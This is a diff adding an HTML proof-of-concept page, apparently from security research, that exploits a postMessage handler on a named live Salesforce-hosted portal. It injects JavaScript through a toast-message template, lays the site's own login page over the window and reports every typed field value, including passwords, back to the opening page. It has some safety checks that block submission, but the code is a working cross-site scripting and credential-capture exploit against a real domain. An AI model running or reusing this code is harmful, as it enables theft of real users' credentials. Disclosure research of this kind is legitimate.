@@ -1,0 +1,69 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>postMessage origin check test 1277 v4</title></head>
+<body>
+<h1>postMessage origin check test (1277, v4)</h1>
+<p>Security test page. The button opens an Early Warning page and posts it a message. This page then shows what that page's origin sends back. Use made-up values only. Nothing is stored or sent to a server.</p>
+<p>This page's origin: <b id="o"></b></p>
+<button id="go" style="font-size:20px">Open</button>
+<p id="s"></p>
+<pre id="log" style="background:#111;color:#0f0;padding:1em;min-height:12em;white-space:pre-wrap"></pre>
+<script>
+// Usage: sender-1277-v4.html                        opens the defaults below
+//    or: sender-1277-v4.html#START_PAGE|/same/origin/page/to/show
+var $ = function (i) { return document.getElementById(i); };
+$("o").textContent = location.origin;
+var h = decodeURIComponent(location.hash.slice(1)).split("|");
+var T = h[0] || "https://zelleservice.my.site.com/developer/s/", FORM = h[1] || "/partnerportal/SiteLogin";
+
+// Runs in the target's origin. Opens the site's own page in a full-size same-origin frame and reads what is typed.
+function payload(start) {
+  if (window.__t1277) return; window.__t1277 = 1;
+  var send = function (o) { opener.postMessage(o, "*"); };
+  send({t: "running", domain: document.domain});
+  alert(document.domain);
+  var f = document.createElement("iframe");
+  f.src = start; f.style.cssText = "position:fixed;inset:0;width:100%;height:100%;border:0;background:#fff;z-index:2147483647";
+  f.onload = function () {
+    var w = f.contentWindow, url = w.location.href;
+    if (url === "about:blank") return;
+    // Test safety: nothing can be submitted from the framed page.
+    w.HTMLFormElement.prototype.submit = w.HTMLFormElement.prototype.requestSubmit = function () {};
+    w.addEventListener("submit", function (e) { e.preventDefault(); e.stopImmediatePropagation(); send({t: "submit blocked"}); }, true);
+    // updatepassword only: the page's own checker stops with an error when no valid reset link was used.
+    if (/updatepassword/.test(start)) ["keyup", "blur"].forEach(function (n) { w.addEventListener(n, function (e) { e.stopImmediatePropagation(); }, true); });
+    w.addEventListener("input", function (e) {
+      var i = e.composedPath()[0];
+      send({t: "typed", field: (i.name || i.type).split(":").pop(), type: i.type, value: i.value});
+    }, true);
+    history.replaceState(null, "", url);
+    document.title = w.document.title;
+    send({t: "page", url: url});
+  };
+  // Test safety: never follow the frame to another page.
+  var g = setInterval(function () {
+    var p = f.contentWindow.location.pathname;
+    if (p !== start && p !== "blank" && p !== "/") { clearInterval(g); send({t: "stopped", url: p}); f.src = "about:blank"; }
+  }, 50);
+  document.body.appendChild(f);
+}
+var CODE = "((" + payload + ")(" + JSON.stringify(FORM) + "),function(){return {label:'ok'}})";
+var P = {event: "force:showToast", arguments: {message: "Test notice 1277.", mode: "sticky", messageTemplate: "Test notice 1277 {0}",
+  messageTemplateData: [{exprType: "FUNCTION", byValue: false, args: [], code: CODE}]}};
+var w, t, n = 0, seen = {};
+function show() { $("log").textContent = Object.keys(seen).map(function (k) { return seen[k]; }).join("\n"); }
+window.addEventListener("message", function (e) {
+  if (!w || e.source !== w) return;
+  clearInterval(t);
+  var d = e.data, k = d.t === "typed" ? "typed " + d.field : d.t;
+  seen[k] = "from " + e.origin + "  " + JSON.stringify(d); show();
+});
+$("go").onclick = function () {
+  if (!/^https:\/\//.test(T)) return;
+  w = window.open(T, "_blank"); n = 0; clearInterval(t);
+  t = setInterval(function () {
+    if (++n > 12) { clearInterval(t); return; }
+    try { w.postMessage(JSON.stringify(P), new URL(T).origin); $("s").textContent = "messages sent: " + n; } catch (e) {}
+  }, 2500);
+};
+</script>
+</body></html>
